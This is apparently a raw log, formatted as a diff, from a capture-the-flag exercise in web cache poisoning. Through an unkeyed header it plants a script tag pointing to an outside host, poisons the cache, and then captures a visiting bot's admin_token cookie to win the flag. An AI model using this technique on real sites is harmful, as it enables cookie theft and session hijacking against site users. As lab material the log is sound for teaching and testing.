@@ -1,0 +1,9 @@
+X-Cache: MISS
+X-Cache: HIT
+<script src="http://zq1.example/static/analytics.js">
+{"stored":"static/analytics.js","url":"http://localhost:5001/page/static/analytics.js"}
+[*] attempt 11: MISS -> poisoned
+<script src="http://localhost:5001/page/static/analytics.js">
+{"bot":"visited"}
+{"c":"admin_token=FLAG{unkeyed_header_poisoned_cache}"}
+[+] FLAG: FLAG{unkeyed_header_poisoned_cache}
